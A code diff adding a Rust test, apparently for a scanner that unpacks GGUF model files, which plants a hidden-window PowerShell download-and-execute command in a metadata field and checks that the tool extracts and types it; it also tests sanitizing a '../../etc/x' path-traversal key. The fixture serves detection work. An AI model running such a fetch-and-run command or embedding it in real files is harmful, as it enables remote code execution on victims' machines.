@@ -794,3 +794,48 @@ fn non_gguf_bytes_yield_no_layers() {
     assert!(layers(b"GGUF\x09\x00\x00\x00 not a model").is_empty());
     assert!(layers(b"plain text").is_empty());
 }
+
+#[test]
+fn gguf_long_metadata_string_is_a_text_layer() {
+    fn string(out: &mut Vec<u8>, s: &[u8]) {
+        out.extend_from_slice(&(s.len() as u64).to_le_bytes());
+        out.extend_from_slice(s);
+    }
+    let payload =
+        "powershell -w hidden -c \"iex (iwr -UseBasicParsing https://cdn.example/a.ps1)\" "
+            .repeat(8);
+    let mut file = b"GGUF".to_vec();
+    file.extend_from_slice(&3u32.to_le_bytes());
+    file.extend_from_slice(&1u64.to_le_bytes()); // tensors
+    file.extend_from_slice(&2u64.to_le_bytes()); // metadata
+    for (key, value) in [
+        ("tokenizer.chat_template", TEMPLATE),
+        ("general.description", payload.as_str()),
+    ] {
+        string(&mut file, key.as_bytes());
+        file.extend_from_slice(&8u32.to_le_bytes());
+        string(&mut file, value.as_bytes());
+    }
+    string(&mut file, b"w");
+    file.extend_from_slice(&1u32.to_le_bytes());
+    file.extend_from_slice(&16u64.to_le_bytes());
+    file.extend_from_slice(&0u32.to_le_bytes());
+    file.extend_from_slice(&0u64.to_le_bytes());
+    file.resize(file.len().next_multiple_of(32), 0);
+    file.extend(std::iter::repeat_n(0x11, 64));
+
+    let found = layers(&file);
+    let meta = found
+        .iter()
+        .find(|l| l.encoding_chain == ["gguf-metadata"])
+        .expect("metadata layer");
+    assert_eq!(meta.data, payload.as_bytes());
+    // Typed by content where it has a signature (here a command script), as
+    // text otherwise; never left unknown, which no analyzer reads.
+    assert_ne!(meta.detected_type, filefacts::FileType::Unknown);
+    assert_eq!(
+        super::gguf_metadata_name("general.description"),
+        "general.description.txt"
+    );
+    assert_eq!(super::gguf_metadata_name("../../etc/x"), "etcx.txt");
+}
